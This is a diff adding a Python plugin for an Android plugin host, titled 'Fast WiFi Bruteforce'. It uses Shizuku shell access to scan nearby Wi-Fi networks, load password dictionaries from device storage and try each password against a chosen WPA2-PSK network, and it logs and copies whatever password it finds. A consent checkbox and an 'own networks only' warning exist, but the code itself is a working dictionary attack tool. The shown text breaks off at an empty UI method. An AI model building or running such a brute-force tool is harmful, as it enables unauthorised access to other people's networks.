@@ -1,0 +1,1591 @@
+__id__ = "fast_wifi_bruteforce"
+__name__ = "Fast WiFi Bruteforce"
+__version__ = "9.5.1"
+__author__ = "Security Researcher"
+__description__ = "Сканирование Wi-Fi и проверка WPA2-PSK"
+__icon__ = "rounded:wifi_password"
+__permissions__ = ["files", "shizuku"]
+
+import os
+import io
+import re
+import json
+import time
+import threading
+
+
+class FastWiFiBruteforce(BasePlugin):
+    MAX_FILE = 10_000_000
+    MAX_LOGS = 300
+    MAX_RESULTS = 100
+    MAX_DICTS = 16
+    MAX_PASSWORDS = 200_000
+    STATE_KEY = "state_v951"
+
+    SECURITY_NAMES = {
+        "psk": "WPA2-Personal",
+        "sae": "WPA3-Personal",
+        "eap": "Enterprise",
+        "open": "Открытая",
+        "other": "Другой тип",
+        "unknown": "Не определена",
+    }
+
+    SECURITY_EMOJI = {
+        "psk": "🔒",
+        "sae": "🔐",
+        "eap": "🏢",
+        "open": "🌐",
+        "other": "❓",
+        "unknown": "❔",
+    }
+
+    SCAN_PREFIX = re.compile(
+        r"^\s*"
+        r"(?P<bssid>(?:[0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2})"
+        r"\s+(?P<frequency>\d+)"
+        r"\s+(?P<rssi>-?\d+)"
+        r"(?:\s*\([^)]*\))?"
+        r"\s+(?P<age>\S+)"
+        r"[ \t](?P<tail>.*)$"
+    )
+    FLAGS_SUFFIX = re.compile(r"(?P<flags>(?:\[[^\]\r\n]*\])+)\s*$")
+    MAC_PREFIX = re.compile(r"^\s*(?:[0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2}\b")
+
+    SHELL_HARD_ERROR = re.compile(
+        r"(?im)^\s*(?:"
+        r"unknown command\b|"
+        r"unknown option\b|"
+        r"command not found\b|"
+        r"permission denied\b"
+        r")"
+    )
+
+    def __init__(self, *args, **kwargs):
+        self._ready = False
+        self._init_error = ""
+        self._thread = None
+        self._stop = threading.Event()
+        self._shell_lock = threading.Lock()
+        self._log_lock = threading.RLock()
+
+        self._busy = False
+        self._running = False
+        self._scanning = False
+        self._page = "main"
+        self._logs = []
+
+        self._uid = ""
+        self._shizuku_ok = False
+        self._cmd_ok = False
+
+        self._network = {}
+        self._networks = []
+        self._scan_raw = ""
+        self._scan_time = ""
+        self._scan_attempted = False
+        self._scan_unparsed = 0
+        self._show_raw = False
+        self._network_filter = ""
+
+        self._dicts = {}
+        self._enabled_dicts = []
+        self._folder = "/sdcard/Download"
+        self._files = []
+        self._results = []
+        self._query = ""
+        self._depth = 4
+
+        self._consent = False
+        self._settle = 9.0
+        self._checked = 0
+        self._total = 0
+        self._speed = 0.0
+        self._eta = 0.0
+        self._found_password = ""
+        self._reveal = False
+        self._outcome = "Готов к работе"
+
+        self._refresh_warning = False
+        self._copy_flash = 0
+
+        try:
+            super().__init__(*args, **kwargs)
+        except Exception as exc:
+            self._init_error = str(exc)
+
+    # ─────────────────── Утилиты ───────────────────
+
+    @staticmethod
+    def _text(value):
+        if value is None:
+            return ""
+        if isinstance(value, bytes):
+            return value.decode("utf-8", errors="replace")
+        if isinstance(value, (list, tuple)):
+            return "\n".join(FastWiFiBruteforce._text(x) for x in value)
+        return str(value)
+
+    @staticmethod
+    def _shq(value):
+        value = str(value)
+        if "\x00" in value:
+            raise ValueError("NUL недопустим в shell-аргументе")
+        return "'" + value.replace("'", "'\\''") + "'"
+
+    @staticmethod
+    def _path(value):
+        path = os.path.normpath(str(value or "/sdcard"))
+        if path != "/sdcard" and not path.startswith("/sdcard/"):
+            raise ValueError("Разрешены только пути внутри /sdcard")
+        if any(c in path for c in ("\x00", "\r", "\n")):
+            raise ValueError("Недопустимое имя файла")
+        return path
+
+    @staticmethod
+    def _bool(value):
+        if isinstance(value, str):
+            return value.lower() in ("true", "1", "yes", "on")
+        return bool(value)
+
+    @staticmethod
+    def _valid_password(value):
+        if any(c in value for c in ("\x00", "\r", "\n")):
+            return False
+        try:
+            size = len(value.encode("utf-8"))
+        except UnicodeError:
+            return False
+        if 8 <= len(value) and 8 <= size <= 63:
+            return True
+        return len(value) == 64 and re.fullmatch(
+            r"[0-9a-fA-F]{64}", value) is not None
+
+    @staticmethod
+    def _format_eta(seconds):
+        try:
+            seconds = int(max(0, round(float(seconds))))
+        except (TypeError, ValueError):
+            return "—"
+        if seconds <= 0:
+            return "—"
+        if seconds < 60:
+            return "{} с".format(seconds)
+        if seconds < 3600:
+            return "{} мин {} с".format(seconds // 60, seconds % 60)
+        return "{} ч {} мин".format(seconds // 3600, (seconds % 3600) // 60)
+
+    # ─────────────────── Логи ───────────────────
+
+    def _log(self, level, message):
+        text = self._text(message).replace("\x00", "")[:700]
+        stamp = time.strftime("%H:%M:%S")
+        with self._log_lock:
+            self._logs.append((level, stamp, text))
+            self._logs = self._logs[-self.MAX_LOGS:]
+
+    def _toast(self, message):
+        try:
+            if self._ready:
+                self.toast(self._text(message))
+        except Exception:
+            pass
+
+    def _refresh(self):
+        if not self._ready:
+            return
+        try:
+            self.refresh()
+        except Exception:
+            if not self._refresh_warning:
+                self._refresh_warning = True
+                self._log("warning", "Автообновление UI недоступно")
+
+    def _bind(self, callback, *bound_args):
+        def invoke(*args, **kwargs):
+            if not self._ready:
+                return None
+            try:
+                return callback(*bound_args)
+            except Exception as exc:
+                self._log("error", str(exc)[:240])
+                self._toast("Ошибка. Смотри журнал.")
+            finally:
+                self._refresh()
+            return None
+        return invoke
+
+    def _value(self, callback, refresh=False):
+        def invoke(value=None, *args, **kwargs):
+            if not self._ready:
+                return None
+            try:
+                return callback(value)
+            except Exception as exc:
+                self._log("error", str(exc)[:240])
+            finally:
+                if refresh:
+                    self._refresh()
+            return None
+        return invoke
+
+    def _go(self, page):
+        self._page = page
+
+    def _save(self):
+        try:
+            self.set_setting(self.STATE_KEY, {
+                "network": dict(self._network),
+                "folder": self._folder,
+                "dicts": [{"path": p} for p in self._dicts],
+                "enabled": list(self._enabled_dicts),
+                "settle": self._settle,
+            })
+        except Exception as exc:
+            self._log("warning", "save: " + str(exc)[:180])
+
+    # ─────────────────── Lifecycle ───────────────────
+
+    def on_plugin_load(self):
+        if self._init_error:
+            raise RuntimeError(self._init_error)
+        if self._thread is not None and self._thread.is_alive():
+            raise RuntimeError("Предыдущая операция ещё завершается")
+
+        self._self_test_parser()
+
+        self._stop.clear()
+        self._busy = False
+        self._running = False
+        self._scanning = False
+        self._consent = False
+        self._copy_flash = 0
+
+        saved = self.get_setting(self.STATE_KEY, {})
+        if isinstance(saved, str):
+            try:
+                saved = json.loads(saved)
+            except Exception:
+                saved = {}
+        if not isinstance(saved, dict):
+            saved = {}
+
+        network = saved.get("network")
+        self._network = (
+            dict(network) if isinstance(network, dict)
+            and isinstance(network.get("ssid"), str) else {}
+        )
+        if self._network.get("ssid"):
+            self._network["ssid"] = str(self._network["ssid"]).strip()
+
+        try:
+            self._folder = self._path(saved.get("folder", "/sdcard/Download"))
+        except Exception:
+            self._folder = "/sdcard/Download"
+
+        try:
+            self._settle = max(3.0, min(20.0, float(saved.get("settle", 9.0))))
+        except Exception:
+            self._settle = 9.0
+
+        self._dicts = {}
+        records = saved.get("dicts", [])
+        if isinstance(records, list):
+            for record in records[:self.MAX_DICTS]:
+                if not isinstance(record, dict) or not record.get("path"):
+                    continue
+                try:
+                    path = self._path(record["path"])
+                except Exception:
+                    continue
+                self._dicts[path] = {
+                    "path": path,
+                    "name": os.path.basename(path),
+                    "count": None,
+                    "valid": None,
+                }
+
+        enabled = saved.get("enabled", [])
+        self._enabled_dicts = []
+        if isinstance(enabled, list):
+            for path in enabled:
+                if (isinstance(path, str) and path in self._dicts
+                        and path not in self._enabled_dicts):
+                    self._enabled_dicts.append(path)
+
+        self.add_module(
+            title="Fast WiFi Bruteforce",
+            description="Сети · словари · разрешённый аудит",
+            icon="rounded:wifi_password",
+            screen="main",
+            section="PLUGINS"
+        )
+
+        self._ready = True
+        self._log("info", "Fast WiFi Bruteforce {}. Готов.".format(__version__))
+        self._log("warning", "Только свои сети или с разрешения владельца.")
+
+    def on_plugin_unload(self):
+        self._ready = False
+        self._running = False
+        self._stop.set()
+        self._save()
+        self._found_password = ""
+        self._reveal = False
+
+    # ─────────────────── Потоки и shell ───────────────────
+
+    def _launch(self, job, kind="io"):
+        if not self._ready:
+            return
+        if self._busy or (self._thread is not None and self._thread.is_alive()):
+            self._toast("Дождитесь завершения")
+            return
+
+        self._stop.clear()
+        self._busy = True
+        self._running = kind == "audit"
+        self._scanning = kind == "scan"
+
+        def worker():
+            try:
+                if self._ready:
+                    job()
+            except Exception as exc:
+                if not self._stop.is_set():
+                    self._outcome = "Ошибка: " + str(exc)[:160]
+                    self._log("error", "worker: " + str(exc)[:240])
+            finally:
+                self._running = False
+                self._scanning = False
+                self._busy = False
+                self._refresh()
+
+        try:
+            self._thread = threading.Thread(target=worker, daemon=True)
+            self._thread.start()
+        except Exception:
+            self._busy = False
+            self._running = False
+            self._scanning = False
+            raise
+
+        self._refresh()
+
+    def _shell(self, command, sensitive=False, allow_failure=False):
+        if not self._ready or self._stop.is_set():
+            raise RuntimeError("Операция отменена")
+
+        self._log("info",
+                  "$ [команда с закрытым содержимым]" if sensitive
+                  else "$ " + command)
+
+        try:
+            with self._shell_lock:
+                if self._stop.is_set():
+                    raise RuntimeError("Операция отменена")
+                result = self.shizuku(command)
+
+            if result is None:
+                raise RuntimeError("Shizuku вернул None")
+
+            if isinstance(result, bytes):
+                result = self._text(result)
+
+            if isinstance(result, str) and result.lstrip().startswith("{"):
+                try:
+                    decoded = json.loads(result)
+                    if isinstance(decoded, dict):
+                        result = decoded
+                except (ValueError, TypeError):
+                    pass
+
+            stderr = ""
+            if isinstance(result, dict):
+                stdout = ""
+                for key in ("out", "stdout", "output"):
+                    if result.get(key) is not None:
+                        stdout = self._text(result[key])
+                        break
+                stderr = self._text(
+                    result.get("err") if result.get("err") is not None
+                    else result.get("stderr")
+                )
+                failed = result.get("ok") is False
+                code = None
+                for key in ("code", "exitCode", "exit_code", "returncode"):
+                    if result.get(key) is not None:
+                        code = result[key]
+                        break
+                if code is not None:
+                    try:
+                        failed = failed or int(code) != 0
+                    except (ValueError, TypeError):
+                        pass
+                if failed and not allow_failure:
+                    raise RuntimeError((stderr or stdout or "shell error")[:240])
+            else:
+                stdout = self._text(result)
+
+            combined = stdout + "\n" + stderr
+            if self.SHELL_HARD_ERROR.search(combined) and not allow_failure:
+                raise RuntimeError((stderr or stdout or "shell error")[:240])
+
+            if sensitive:
+                self._log("info", "Ответ получен; содержимое скрыто")
+            else:
+                self._log("info", (stdout or stderr).strip()[:500] or "Пустой stdout")
+
+            return stdout
+
+        except Exception:
+            if sensitive:
+                raise RuntimeError("Ошибка закрытой shell-команды") from None
+            raise
+
+    def _require_shizuku(self):
+        self._shizuku_ok = False
+        uid = self._shell("id -u").strip()
+        self._uid = uid
+        if uid not in ("2000", "0"):
+            raise RuntimeError("Нужен UID 2000, получено: " + (uid or "?"))
+        self._shizuku_ok = True
+
+    def _diagnose(self):
+        try:
+            self._require_shizuku()
+            help_text = self._shell("cmd wifi help", allow_failure=True)
+            has_connect = "connect-network" in help_text
+            has_wpa2 = "wpa2" in (help_text or "").lower()
+            self._cmd_ok = has_connect and has_wpa2
+            if self._cmd_ok:
+                self._log("success", "WPA2 доступен")
+            else:
+                self._log("error", "connect-network не найдена")
+            probe = self._shell("cmd wifi connect-network 2>&1",
+                                allow_failure=True)
+            first_line = (probe or "").strip().splitlines()
+            first_line = first_line[0][:200] if first_line else "(пусто)"
+            self._log("info", "probe: " + first_line)
+            self._shell("cmd wifi status", allow_failure=True)
+            self._outcome = ("Диагностика: OK" if self._cmd_ok
+                             else "Диагностика: недоступно")
+        except Exception as exc:
+            self._log("error", "diagnose: " + str(exc)[:200])
+
+    def _stop_work(self):
+        if not self._busy:
+            return
+        self._running = False
+        self._stop.set()
+        self._outcome = "Остановка…"
+        self._log("warning", "Запрошена остановка")
+
+    # ─────────────────── Сканирование ───────────────────
+
+    @staticmethod
+    def _security(flags):
+        flags = (flags or "").upper()
+        if not flags:
+            return "unknown"
+        if any(tag in flags for tag in ("EAP", "802.1X", "IEEE8021X")):
+            return "eap"
+        if "PSK" in flags and ("WPA2" in flags or "RSN" in flags):
+            return "psk"
+        if "SAE" in flags:
+            return "sae"
+        if any(tag in flags for tag in
+               ("WEP", "WPA", "RSN", "OWE", "PSK", "DPP", "?")):
+            return "other"
+        return "open" if "[ESS]" in flags else "unknown"
+
+    @staticmethod
+    def _band(frequency):
+        if 2400 <= frequency < 2500:
+            return "2.4 ГГц"
+        if 4900 <= frequency < 5925:
+            return "5 ГГц"
+        if 5925 <= frequency <= 7125:
+            return "6 ГГц"
+        return "{} МГц".format(frequency)
+
+    @staticmethod
+    def _signal(rssi):
+        if rssi >= -55:
+            return "▂▄▆█  Отличный"
+        if rssi >= -67:
+            return "▂▄▆░  Хороший"
+        if rssi >= -75:
+            return "▂▄░░  Средний"
+        return "▂░░░  Слабый"
+
+    @classmethod
+    def _parse_scan_line(cls, line):
+        match = cls.SCAN_PREFIX.match(line)
+        if not match:
+            return None
+        tail = match.group("tail")
+        ssid = ""
+        flags = ""
+        if (len(tail) >= 33 and tail[32].isspace()
+                and tail[33:].lstrip().startswith("[")):
+            ssid = tail[:32].rstrip()
+            flags = tail[33:].strip()
+        else:
+            flag_match = cls.FLAGS_SUFFIX.search(tail)
+            if flag_match:
+                ssid = tail[:flag_match.start()].strip()
+                flags = flag_match.group("flags").strip()
+            else:
+                ssid = tail.strip()
+
+        ssid = ssid.strip().strip("\t").strip()
+
+        frequency = int(match.group("frequency"))
+        rssi = int(match.group("rssi"))
+        if not 0 < frequency < 100000 or not -127 <= rssi <= 0:
+            return None
+
+        return {
+            "ssid": ssid,
+            "bssid": match.group("bssid").lower(),
+            "frequency": frequency,
+            "rssi": rssi,
+            "age": match.group("age"),
+            "flags": flags,
+            "security": cls._security(flags),
+        }
+
+    @classmethod
+    def _self_test_parser(cls):
+        cases = [
+            ("aa:bb:cc:dd:ee:01 2412 -48 0.125 Home WiFi [WPA2-PSK-CCMP][ESS]",
+             "Home WiFi", -48),
+            ("aa:bb:cc:dd:ee:02 5180 -61(0:-62/1:-60) 1.250 Office [RSN-PSK-CCMP][ESS]",
+             "Office", -61),
+            ("aa:bb:cc:dd:ee:03 2462 -72(0: -73) ___?___ Guest [ESS]",
+             "Guest", -72),
+            ("aa:bb:cc:dd:ee:04 5975 -54 0.010 "
+             + "{:<32} {}".format("WiFi [Home]", "[RSN-SAE-CCMP][ESS]"),
+             "WiFi [Home]", -54),
+            ("44:f7:70:09:0c:fd 2437 -46(0:-48/1:-50) 3,987    Xiaomi_59A9",
+             "Xiaomi_59A9", -46),
+        ]
+        for line, ssid, rssi in cases:
+            parsed = cls._parse_scan_line(line)
+            if (parsed is None or parsed["ssid"] != ssid
+                    or parsed["rssi"] != rssi):
+                raise RuntimeError("Тест парсера: " + repr(line[:80]))
+
+    def _begin_scan(self):
+        if self._busy:
+            self._toast("Сначала завершите текущую операцию")
+            return
+        self._page = "networks"
+        self._launch(self._scan, "scan")
+
+    def _scan(self):
+        self._outcome = "Сканирование Wi-Fi…"
+        self._scan_attempted = True
+        self._require_shizuku()
+
+        try:
+            self._shell("cmd wifi start-scan", allow_failure=True)
+        except Exception:
+            if self._stop.is_set():
+                return
+            self._log("warning", "Скан не запустился, читаю кэш")
+
+        if self._stop.wait(5.0):
+            self._outcome = "Сканирование остановлено"
+            return
+
+        output = self._shell("cmd wifi list-scan-results", allow_failure=True)
+        if self._stop.is_set():
+            return
+
+        self._scan_raw = output[:50000]
+        records = {}
+        unmatched = 0
+
+        for line in output.splitlines():
+            if self._stop.is_set():
+                self._outcome = "Сканирование остановлено"
+                return
+            item = self._parse_scan_line(line)
+            if item is None:
+                if self.MAC_PREFIX.match(line):
+                    unmatched += 1
+                continue
+            records[item["bssid"]] = item
+
+        networks = sorted(records.values(), key=lambda x: x["rssi"], reverse=True)
+        self._networks = networks[:self.MAX_RESULTS]
+        self._scan_unparsed = unmatched
+        self._scan_time = time.strftime("%H:%M:%S")
+        self._outcome = "Найдено: {}".format(len(networks))
+
+        self._log("success" if networks else "warning",
+                  "{}. Не разобрано: {}.".format(self._outcome, unmatched))
+        if networks:
+            self._toast("Сети найдены")
+        self._refresh()
+
+    def _select_network(self, network):
+        if self._busy:
+            self._toast("Дождитесь завершения операции")
+            return
+        ssid = str(network.get("ssid", "") or "").strip()
+        if not ssid:
+            self._toast("У скрытой сети нет SSID")
+            return
+        self._network = dict(network)
+        self._network["ssid"] = ssid
+        self._found_password = ""
+        self._reveal = False
+        self._consent = False
+        self._checked = 0
+        self._total = 0
+        self._speed = 0.0
+        self._eta = 0.0
+        self._outcome = "Сеть: " + ssid
+        self._save()
+        self._log("info", "Выбрана сеть: [" + ssid + "]")
+        self._toast("Выбрано: " + ssid)
+        self._page = "main"
+
+    def _set_filter(self, value):
+        self._network_filter = self._text(value)[:100]
+
+    def _toggle_raw(self):
+        self._show_raw = not self._show_raw
+
+    # ─────────────────── Файлы ───────────────────
+
+    def _open_browser(self, path=None):
+        if self._busy:
+            self._toast("Дождитесь завершения операции")
+            return
+        destination = self._path(path or self._folder)
+        self._page = "browser"
+        self._launch(lambda: self._browse(destination))
+
+    def _browse(self, path):
+        self._require_shizuku()
+        path = self._path(path)
+        output = self._shell("ls -1F {} 2>&1 | head -100".format(self._shq(path)))
+        if any(m in output for m in
+               ("Permission denied", "No such file", "Not a directory")):
+            raise RuntimeError("Каталог недоступен: " + path)
+
+        entries = []
+        for name in output.splitlines()[:self.MAX_RESULTS]:
+            if not name or name in (".", "..", "./", "../"):
+                continue
+            is_folder = name.endswith("/")
+            if is_folder:
+                name = name[:-1]
+            elif name.endswith(("@", "|", "=", "*")):
+                continue
+            if "/" in name:
+                continue
+            entries.append({
+                "name": name,
+                "path": self._path(os.path.join(path, name)),
+                "folder": is_folder,
+            })
+
+        if self._stop.is_set():
+            return
+        self._folder = path
+        self._files = sorted(entries,
+                             key=lambda x: (not x["folder"], x["name"].casefold()))
+        self._save()
+
+    def _set_query(self, value):
+        if not self._busy:
+            self._query = self._text(value)[:100]
+
+    def _set_depth(self, value):
+        if not self._busy:
+            self._depth = max(2, min(6, int(round(float(value)))))
+
+    def _search_files(self, all_files=False):
+        self._require_shizuku()
+        query = "" if all_files else self._query.strip()
+        query = (query.replace("[", "[[]").replace("*", "[*]")
+                 .replace("?", "[?]"))
+        pattern = "*" + query + "*.txt"
+        output = self._shell(
+            "find /sdcard/ -maxdepth {} -type f -iname {} "
+            "2>/dev/null | head -100".format(self._depth, self._shq(pattern))
+        )
+        paths = []
+        for line in output.splitlines()[:self.MAX_RESULTS]:
+            if self._stop.is_set():
+                return
+            try:
+                path = self._path(line.strip())
+            except Exception:
+                continue
+            if path not in paths:
+                paths.append(path)
+        self._results = paths
+        self._log("info", "Найдено файлов: {}".format(len(paths)))
+
+    def _read_dictionary(self, path):
+        path = self._path(path)
+        quoted = self._shq(path)
+        size_text = self._shell(
+            "[ -f {0} ] && stat -c %s {0}".format(quoted)).strip()
+        try:
+            size = int(size_text)
+        except (TypeError, ValueError):
+            raise RuntimeError("Не удалось определить размер")
+        if not 0 <= size <= self.MAX_FILE:
+            raise RuntimeError("Лимит 10 МБ")
+
+        text = self._shell("head -c {} {}".format(self.MAX_FILE + 1, quoted),
+                           sensitive=True)
+        if len(text.encode("utf-8")) > self.MAX_FILE:
+            raise RuntimeError("Файл превышает лимит")
+        if "\x00" in text or "\ufffd" in text:
+            raise RuntimeError("Нужен UTF-8 без NUL")
+
+        passwords = []
+        count = 0
+        with io.StringIO(text.lstrip("\ufeff")) as stream:
+            for line in stream:
+                if self._stop.is_set():
+                    raise RuntimeError("Чтение остановлено")
+                password = line[:-1] if line.endswith("\n") else line
+                if password.endswith("\r"):
+                    password = password[:-1]
+                count += 1
+                if self._valid_password(password):
+                    passwords.append(password)
+                    if len(passwords) > self.MAX_PASSWORDS:
+                        raise RuntimeError("Лимит паролей")
+        metadata = {
+            "path": path,
+            "name": os.path.basename(path),
+            "count": count,
+            "valid": len(passwords),
+        }
+        return metadata, passwords
+
+    def _import_dictionary(self, path):
+        self._require_shizuku()
+        path = self._path(path)
+        if path not in self._dicts and len(self._dicts) >= self.MAX_DICTS:
+            raise RuntimeError("Максимум 16 словарей")
+        metadata, passwords = self._read_dictionary(path)
+        passwords.clear()
+        if self._stop.is_set():
+            return
+        self._dicts[path] = metadata
+        if path not in self._enabled_dicts:
+            self._enabled_dicts.append(path)
+        self._save()
+        self._log("success", "Добавлен {}: строк {}, валидных {}.".format(
+            metadata["name"], metadata["count"], metadata["valid"]))
+        self._toast("Словарь добавлен")
+
+    def _enable_dictionary(self, path, value):
+        if self._busy or path not in self._dicts:
+            return
+        enabled = self._bool(value)
+        if enabled and path not in self._enabled_dicts:
+            self._enabled_dicts.append(path)
+        elif not enabled:
+            self._enabled_dicts = [x for x in self._enabled_dicts if x != path]
+        self._save()
+
+    def _delete_dictionary(self, path):
+        if self._busy:
+            return
+        self._dicts.pop(path, None)
+        self._enabled_dicts = [x for x in self._enabled_dicts if x != path]
+        self._save()
+        self._log("info", "Словарь убран из списка")
+
+    def _combined_passwords(self):
+        combined = []
+        for path in list(self._enabled_dicts):
+            if self._stop.is_set():
+                raise RuntimeError("Загрузка остановлена")
+            if path not in self._dicts:
+                continue
+            metadata, passwords = self._read_dictionary(path)
+            self._dicts[path] = metadata
+            if len(combined) + len(passwords) > self.MAX_PASSWORDS:
+                passwords.clear()
+                combined.clear()
+                raise RuntimeError("Суммарный лимит паролей")
+            combined.extend(passwords)
+            passwords.clear()
+        return combined
+
+    # ─────────────────── Проверка сети ───────────────────
+
+    @staticmethod
+    def _connected_ssid(output):
+        for line in str(output or "").splitlines():
+            match = re.match(r"^\s*Wifi is connected to\s+(.+?)\s*$",
+                             line, re.IGNORECASE)
+            if match:
+                ssid = match.group(1)
+                if len(ssid) >= 2 and ssid[0] == ssid[-1] == '"':
+                    ssid = ssid[1:-1]
+                return ssid.strip()
+        return None
+
+    def _set_consent(self, value):
+        if not self._busy:
+            self._consent = self._bool(value)
+
+    def _set_settle(self, value):
+        if not self._busy:
+            self._settle = max(3.0, min(20.0, round(float(value))))
+            self._save()
+
+    def _start_audit(self):
+        self._log("info", "=== Начало аудита ===")
+        self._log("info", "consent={}, network={}, dicts={}".format(
+            self._consent, bool(self._network.get("ssid")),
+            len(self._enabled_dicts)))
+
+        if self._busy:
+            self._toast("Дождитесь завершения")
+            return
+        if not self._consent:
+            self._outcome = "Отказ: нет согласия"
+            self._refresh()
+            return
+        if self._network.get("security") != "psk":
+            self._outcome = "Отказ: не WPA2-Personal"
+            self._refresh()
+            return
+        if not self._network.get("ssid"):
+            self._outcome = "Отказ: сеть не выбрана"
+            self._refresh()
+            return
+        if not self._enabled_dicts:
+            self._outcome = "Отказ: нет словарей"
+            self._refresh()
+            return
+
+        self._checked = 0
+        self._total = 0
+        self._speed = 0.0
+        self._eta = 0.0
+        self._found_password = ""
+        self._reveal = False
+        self._outcome = "Загрузка словарей…"
+
+        target = self._network["ssid"].strip()
+        settle = self._settle
+        self._log("info", "Запуск _audit_worker для: [" + target + "]")
+        self._launch(lambda: self._audit_worker(target, settle), "audit")
+
+    def _try_password(self, target, password, settle):
+        if self._stop.is_set():
+            return False
+
+        before = self._shell("cmd wifi status", allow_failure=True)
+        if "Wifi is" not in before:
+            raise RuntimeError("Неизвестный формат cmd wifi status")
+
+        connected = self._connected_ssid(before)
+        if connected == target:
+            raise RuntimeError("Уже подключено к " + target)
+
+        cmd = "cmd wifi connect-network {} wpa2 {}".format(
+            self._shq(target), self._shq(password))
+        self._log("atk", "$ " + cmd[:120] + " [пароль скрыт]")
+
+        try:
+            raw = self.shizuku(cmd)
+            response = ""
+            if isinstance(raw, dict):
+                response = (str(raw.get("out", ""))
+                            or str(raw.get("stdout", ""))
+                            or str(raw.get("err", "")))
+            elif raw is not None:
+                response = str(raw)
+            response_lower = response.lower()[:300]
+
+            if response:
+                self._log("atk", "ответ: " + response_lower[:200])
+
+            if any(x in response_lower for x in (
+                "wrong password",
+                "invalid passphrase",
+                "authentication",
+                "not found",
+                "no network",
+                "failed to connect",
+                "failure"
+            )):
+                return False
+        except Exception as exc:
+            self._log("warning", "connect-network: " + str(exc)[:180])
+            return False
+
+        if self._stop.wait(settle):
+            return False
+
+        status = self._shell("cmd wifi status", allow_failure=True)
+        if "Wifi is" not in status:
+            raise RuntimeError("Не удалось прочитать статус")
+        return self._connected_ssid(status) == target
+
+    def _audit_worker(self, target, settle):
+        passwords = []
+        try:
+            self._log("atk", "Шаг 1: Shizuku")
+            self._require_shizuku()
+            self._log("atk", "Шаг 2: UID=" + (self._uid or "?"))
+
+            self._log("atk", "Шаг 3: probe")
+            probe = self._shell("cmd wifi connect-network 2>&1",
+                                allow_failure=True)
+            probe_first = (probe or "").strip().splitlines()
+            probe_first = probe_first[0][:160] if probe_first else "(пусто)"
+            self._log("atk", "probe: " + probe_first)
+            self._cmd_ok = True
+
+            self._log("atk", "Шаг 4: словари")
+            passwords = self._combined_passwords()
+            self._total = len(passwords)
+            self._log("atk", "Шаг 5: {} паролей".format(self._total))
+
+            if self._stop.is_set():
+                self._outcome = "Остановлено"
+                return
+            if not passwords:
+                raise RuntimeError("Нет допустимых паролей")
+
+            self._outcome = "Проверка выполняется"
+            started = time.monotonic()
+            self._refresh()
+
+            for password in passwords:
+                if self._stop.is_set() or not self._running:
+                    break
+
+                self._log("atk", "Попытка {}/{}".format(
+                    self._checked + 1, self._total))
+
+                try:
+                    observed = self._try_password(target, password, settle)
+                except Exception as inner:
+                    self._log("error", "try: " + str(inner)[:200])
+                    observed = False
+
+                if self._stop.is_set():
+                    break
+
+                self._checked += 1
+                elapsed = max(time.monotonic() - started, 0.001)
+                self._speed = self._checked / elapsed
+                remaining = self._total - self._checked
+                self._eta = (remaining / self._speed) if self._speed > 0 else 0.0
+
+                if observed:
+                    self._found_password = password
+                    self._outcome = "Пароль найден"
+                    self._log("success", "✅ НАЙДЕН: " + password)
+                    break
+                else:
+                    self._log("warning",
+                              "не подошёл: {}/{}".format(
+                                  self._checked, self._total))
+
+                self._refresh()
+
+                if self._checked < self._total and self._stop.wait(0.5):
+                    break
+
+            if self._stop.is_set():
+                self._outcome = "Остановлено"
+            elif self._found_password:
+                self._outcome = "Пароль найден"
+            else:
+                self._outcome = "Провал: словарь закончился"
+
+            self._log("info", "=== Аудит завершён: " + self._outcome + " ===")
+
+        except Exception as exc:
+            if self._stop.is_set():
+                self._outcome = "Остановлено"
+            else:
+                self._outcome = "Ошибка: " + str(exc)[:120]
+                self._log("error", "audit_worker: " + str(exc)[:240])
+        finally:
+            passwords.clear()
+            self._running = False
+            self._refresh()
+
+    def _toggle_reveal(self):
+        self._reveal = not self._reveal
+
+    def _clear_candidate(self):
+        self._found_password = ""
+        self._reveal = False
+        self._copy_flash = 0
+
+    def _copy_candidate(self):
+        try:
+            if not self._found_password:
+                self._toast("Нет кандидата")
+                return
+            android = self.api.getAndroid()
+            ok = android.clipboardSet(self._found_password)
+            if ok:
+                self._copy_flash = time.time()
+                self._toast("Скопировано")
+                self._log("info", "Пароль скопирован")
+        except Exception as exc:
+            self._log("error", "clipboard: " + str(exc)[:180])
+
+    # ─────────────────── Журнал ───────────────────
+
+    def _clear_logs(self):
+        with self._log_lock:
+            self._logs.clear()
+
+    def _logs_ui(self, ui):
+        with self._log_lock:
+            logs = list(self._logs)
+
+        children = [ui.card([
+            ui.text("📋 ЖУРНАЛ", "labelSmall", color="secondary"),
+            ui.text("Записей: {}".format(len(logs)), "bodySmall",
+                    color="secondary"),
+            ui.row([
+                ui.button("🗑 Очистить",
+                          self._bind(self._clear_logs), style="text"),
+            ]),
+        ])]
+
+        if not logs:
+            children.append(ui.card([
+                ui.text("Логи пусты", "bodyMedium", color="secondary"),
+            ]))
+            children.append(self._bottom_nav(ui))
+            return children
+
+        colors = {"error": "error", "warning": "warning",
+                  "success": "success", "info": "secondary"}
+        marks = {"error": "✖", "warning": "⚠", "success": "✔", "info": "•"}
+
+        lines = []
+        for lvl, stamp, msg in reversed(logs[-80:]):
+            lines.append(ui.text(
+                "{} {}  {}".format(marks.get(lvl, "•"), stamp, msg),
+                "labelSmall", color=colors.get(lvl, "secondary")))
+        children.append(ui.card(lines))
+        children.append(self._bottom_nav(ui))
+        return children
+
+    # ─────────────────── UI ───────────────────
+
+    def _button(self, ui, title, cb, *args, enabled=True, style="tonal"):
+        return ui.button(title, self._bind(cb, *args),
+                         enabled=enabled, style=style)
+
+    def _bottom_nav(self, ui):
+        """Единая нижняя навигация — есть на каждой странице.
+        Без вложенных column/row с fill_max_size."""
+        return ui.card([
+            ui.text("🧭  НАВИГАЦИЯ", "labelSmall", color="secondary"),
+            ui.button("🏠  На главную", self._bind(self._go, "main"),
+                      style="filled"),
+            ui.row([
+                ui.button("📡 Сети", self._bind(self._go, "networks"),
+                          style="tonal"),
+                ui.button("📚 Словари", self._bind(self._go, "dicts"),
+                          style="tonal"),
+                ui.button("📋 Логи", self._bind(self._go, "logs"),
+                          style="tonal"),
+            ]),
+        ], padding=16)
+
+    def _navigation(self, ui):
+        labels = [
+            ("main", "🏠 Обзор"),
+            ("networks", "📡 Сети"),
+            ("dicts", "📚 Словари"),
+            ("logs", "📋 Логи"),
+        ]
+        buttons = []
+        for page, title in labels:
+            selected = self._page == page
+            buttons.append(ui.button(
+                ("● " if selected else "") + title,
+                self._bind(self._go, page),
+                style="filled" if selected else "tonal"))
+        return [ui.row(buttons[:2]), ui.row(buttons[2:])]
+
+    # ── Обзор ──
+
+    def _main_ui(self, ui):
